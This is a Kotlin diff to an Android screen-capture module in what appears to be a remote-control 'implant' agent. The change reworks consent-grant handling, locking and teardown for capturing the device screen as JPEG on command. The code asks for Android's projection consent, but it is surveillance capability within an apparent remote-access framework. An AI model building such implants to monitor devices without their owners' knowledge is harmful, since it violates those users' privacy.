@@ -16,6 +16,7 @@ import android.view.WindowManager
 import com.platform.agent.core.CryptoLayer
 import com.platform.agent.core.Logx
 import com.platform.agent.service.ImplantService
+import com.platform.agent.ui.ProjectionGrant
 import org.json.JSONObject
 import java.io.ByteArrayOutputStream
 import java.util.concurrent.CountDownLatch
@@ -36,37 +37,52 @@ object ScreenCaptureModule : ImplantModule {
     }
 
     override fun execute(context: Context, params: JSONObject): JSONObject {
-        // Sync from shared ProjectionGrant if this module has no local grant yet
-        if ((grantCode != Activity.RESULT_OK || grantIntent == null) &&
-            com.platform.agent.ui.ProjectionGrant.hasGrant()
-        ) {
-            setProjectionGrant(
-                com.platform.agent.ui.ProjectionGrant.resultCode(),
-                com.platform.agent.ui.ProjectionGrant.data(),
-            )
+
+        // Refresh from shared grant if we don't have one locally.
+        if ((grantCode != Activity.RESULT_OK || grantIntent == null) && ProjectionGrant.hasGrant()) {
+            setProjectionGrant(ProjectionGrant.resultCode(), ProjectionGrant.data())
         }
 
-        var data = grantIntent
-        if (grantCode != Activity.RESULT_OK || data == null) {
+        val token = ProjectionGrant.current()
+        val localData = grantIntent
+        if (token == null || grantCode != Activity.RESULT_OK || localData == null) {
             val autoPrompt = params.optBoolean("auto_prompt_consent", true)
             if (autoPrompt) {
-                com.platform.agent.ui.ProjectionGrant.setPendingAction {
+                ProjectionGrant.setPendingAction {
                     try { execute(context, params) } catch (_: Exception) {}
                 }
             }
-            val prompted = if (autoPrompt) {
-                com.platform.agent.ui.ProjectionGrant.requestConsentIfNeeded(context)
-            } else false
-            return com.platform.agent.ui.ProjectionGrant.missingConsentResult(prompted)
+            val prompted = if (autoPrompt) ProjectionGrant.requestConsentIfNeeded(context) else false
+            return ProjectionGrant.missingConsentResult(prompted)
                 .put("error", "needs_media_projection_consent")
                 .put("capability", commandName)
                 .put("hint", "Approve Media Projection on the device, then retry screen capture.")
         }
 
+        if (!ScreenLock.acquireOrPreempt("capture", waitMs = 3000L, preemptStream = true)) {
+            return JSONObject()
+                .put("ok", false)
+                .put("error", "screen_busy")
+                .put("holder", ScreenLock.currentHolder() ?: "unknown")
+                .put("hint", "Stop screen_stream first or retry.")
+        }
+
+        try {
+            return doCapture(context, token, params)
+        } finally {
+            ScreenLock.release("capture")
+        }
+    }
+
+    private fun doCapture(
+        context: Context,
+        token: ProjectionGrant.Token,
+        params: JSONObject,
+    ): JSONObject {
         val quality = params.optInt("quality", 75).coerceIn(20, 100)
         val fgs = ImplantService.instance
-        if (fgs == null) return JSONObject().put("ok", false).put("error", "implant_service_unavailable")
-        
+            ?: return JSONObject().put("ok", false).put("error", "implant_service_unavailable")
+
         fgs.upgradeFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
 
         val metrics = DisplayMetrics()
@@ -77,39 +93,60 @@ object ScreenCaptureModule : ImplantModule {
         val density = metrics.densityDpi
 
         val mgr = context.getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
-        
+
         val projection = try {
-            mgr.getMediaProjection(grantCode, data)
+            mgr.getMediaProjection(token.resultCode, Intent(token.data))
         } catch (ex: Exception) {
             Logx.e("ScreenCaptureModule", "getMediaProjection failed", ex)
+            // Token really is dead — invalidate so the next call prompts again.
+            ProjectionGrant.invalidate(token.id)
+            fgs.releaseFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
             return JSONObject().put("ok", false).put("error", ex.message ?: "media_projection_failed")
-        } ?: return JSONObject().put("ok", false).put("error", "media_projection_null")
+        } ?: run {
+            ProjectionGrant.invalidate(token.id)
+            fgs.releaseFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
+            return JSONObject().put("ok", false).put("error", "media_projection_null")
+        }
 
         val thread = HandlerThread("ScreenSnapshotThread").apply { start() }
         val handler = Handler(thread.looper)
         val reader = ImageReader.newInstance(width, height, PixelFormat.RGBA_8888, 2)
+
         val latch = CountDownLatch(1)
         val resultRef = AtomicReference<JSONObject>(
             JSONObject().put("ok", false).put("error", "snapshot_timeout")
         )
+        val firstFrame = java.util.concurrent.atomic.AtomicBoolean(false)
 
         reader.setOnImageAvailableListener({ rdr ->
-            val img = try { rdr.acquireLatestImage() } catch (_: Exception) { null } ?: return@setOnImageAvailableListener
+            if (!firstFrame.compareAndSet(false, true)) {
+                // Drain extras so the reader doesn't stall
+                try { rdr.acquireLatestImage()?.close() } catch (_: Exception) {}
+                return@setOnImageAvailableListener
+            }
+            val img = try { rdr.acquireLatestImage() } catch (_: Exception) { null }
+            if (img == null) {
+                resultRef.set(JSONObject().put("ok", false).put("error", "image_null"))
+                latch.countDown()
+                return@setOnImageAvailableListener
+            }
             try {
                 val plane = img.planes[0]
                 val rowStride = plane.rowStride
                 val pixelStride = plane.pixelStride
                 val rowPadding = rowStride - pixelStride * width
-                val rawBmp = Bitmap.createBitmap(width + rowPadding / pixelStride, height, Bitmap.Config.ARGB_8888)
-                rawBmp.copyPixelsFromBuffer(plane.buffer)
-                val cropped = Bitmap.createBitmap(rawBmp, 0, 0, width, height)
-                rawBmp.recycle()
-                
+                val padded = Bitmap.createBitmap(
+                    width + rowPadding / pixelStride, height, Bitmap.Config.ARGB_8888
+                )
+                padded.copyPixelsFromBuffer(plane.buffer)
+                val cropped = Bitmap.createBitmap(padded, 0, 0, width, height)
+                if (cropped !== padded) padded.recycle()
+
                 val out = ByteArrayOutputStream()
                 cropped.compress(Bitmap.CompressFormat.JPEG, quality, out)
                 cropped.recycle()
                 val jpeg = out.toByteArray()
-                
+
                 resultRef.set(
                     JSONObject()
                         .put("ok", true)
@@ -127,20 +164,33 @@ object ScreenCaptureModule : ImplantModule {
             }
         }, handler)
 
-        val display = projection.createVirtualDisplay(
-            "PlatformScreenSnapshot", width, height, density,
-            DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, reader.surface, null, handler
-        )
+        var display: android.hardware.display.VirtualDisplay? = null
+        try {
+            display = projection.createVirtualDisplay(
+                "PlatformScreenSnapshot", width, height, density,
+                DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, reader.surface, null, handler
+            )
+            latch.await(6, TimeUnit.SECONDS)
+        } catch (ex: Exception) {
+            Logx.e("ScreenCaptureModule", "virtual display error", ex)
+            resultRef.set(JSONObject().put("ok", false).put("error", ex.message ?: "virtual_display_failed"))
+        } finally {
+            // Teardown: display → reader → projection → thread. Never stop()
+            // the projection while the caller might still be expecting it.
+            try { display?.release() } catch (_: Exception) {}
+            try { reader.close() } catch (_: Exception) {}
+            try { projection.stop() } catch (_: Exception) {}
+            try { thread.quitSafely() } catch (_: Exception) {}
+            fgs.releaseFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
+        }
 
-        latch.await(5, TimeUnit.SECONDS)
-        
-        try { display.release() } catch (_: Exception) {}
-        try { reader.close() } catch (_: Exception) {}
-        try { projection.stop() } catch (_: Exception) {}
-        try { thread.quitSafely() } catch (_: Exception) {}
-        
-        fgs.releaseFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
-        
-        return resultRef.get()
+        val result = resultRef.get()
+        // The intent is single-use — invalidate after the capture completes.
+        if (result.optBoolean("ok", false) || result.optString("error") == "snapshot_timeout") {
+            ProjectionGrant.invalidate(token.id)
+            grantCode = Activity.RESULT_CANCELED
+            grantIntent = null
+        }
+        return result
     }
 }
